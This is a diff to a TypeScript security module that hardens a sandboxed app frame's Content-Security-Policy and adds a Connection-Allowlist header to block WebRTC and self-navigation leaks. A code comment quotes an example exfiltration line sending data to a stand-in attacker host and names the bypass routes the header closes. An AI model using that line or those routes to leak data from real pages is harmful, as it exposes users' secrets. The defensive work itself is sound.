@@ -18,10 +18,22 @@
  * exfil (`img-src`/`media-src`/`font-src`), native form POST (`form-action`),
  * and nested-frame GETs (`frame-src`).
  *
- * WHAT IT DOES NOT CONTAIN (booked, do NOT claim closed — §G1a / TRUST_MODES §6,
- * finding C1): frame **self-navigation** (`location = "https://attacker/?d=x"`)
- * is not CSP-blockable (`navigate-to` was dropped from CSP3). One-shot,
- * host-observable, carries a short secret. That is the browser-parity floor.
+ * WHAT THE CSP DOES NOT CONTAIN (§G1a / TRUST_MODES §6):
+ *  - **WebRTC**. `connect-src` does not govern it, and Chromium 159 ignores
+ *    `webrtc 'block'`, so that directive would only look like protection.
+ *  - frame **self-navigation** (`location = "https://attacker/?d=x"`, finding
+ *    C1): `navigate-to` was dropped from CSP3.
+ *
+ * WHAT CLOSES THOSE TWO, AND WHERE:
+ *  - the `Connection-Allowlist` response header (`buildM3ConnectionAllowlist`)
+ *    stops both, on the hardened document and on every document its frame moves
+ *    itself to or embeds. Only Chromium is known to have it. In a browser without
+ *    it, self-navigation stays open as the browser-parity floor.
+ *  - the stub in `m3.html` replaces `RTCPeerConnection` so that an app gets an
+ *    error that names the reason. It is not a boundary: a `blob:` page or a
+ *    `srcdoc` child frame has a fresh constructor.
+ *
+ * The header has no `<meta>` form, so `local.immediately.run` has the stub only.
  *
  * ### The `connect-src 'none'` deviation (the R3-234 architectural finding)
  *
@@ -118,6 +130,32 @@ export const M3_CSP_DIRECTIVES: ReadonlyArray<readonly [string, readonly string[
 /** The serialized policy, as it appears in `m3.html` and in the prod header. */
 export const buildM3Csp = (): string =>
   M3_CSP_DIRECTIVES.map(([name, sources]) => `${name} ${sources.join(' ')}`).join('; ');
+
+/** One `M3_CONNECT_SOURCES` entry as a `Connection-Allowlist` item, or null if it needs none. */
+const toAllowlistItem = (source: string): string | null => {
+  if (source === "'self'") return 'response-origin';
+  // Neither leaves the browser, and both keep working without an entry.
+  if (source === 'blob:' || source === 'data:') return null;
+  // An item is a URL pattern, where a CSP source is a prefix.
+  if (source.startsWith('https://')) return `"${source}*"`;
+  throw new Error(`no Connection-Allowlist form for the connect-src source ${source}`);
+};
+
+/**
+ * The `Connection-Allowlist` header of the M3 documents: the addresses of
+ * `connect-src`, for every kind of connection the frame can open, WebRTC and
+ * navigation included.
+ *
+ * - `redirects=allow`: the default refuses every redirect, even to a listed
+ *   address, and esm.sh and unpkg redirect version ranges. CSP still refuses a
+ *   redirect to an address that is not listed.
+ * - `webrtc` is not mentioned, because the default blocks it and `webrtc=allow`
+ *   reopens the leak.
+ */
+export const buildM3ConnectionAllowlist = (): string => {
+  const items = M3_CONNECT_SOURCES.map(toAllowlistItem).filter((item) => item !== null);
+  return `(${items.join(' ')});redirects=allow`;
+};
 
 /**
  * The `Permissions-Policy` served alongside the M3 document (prod header only —
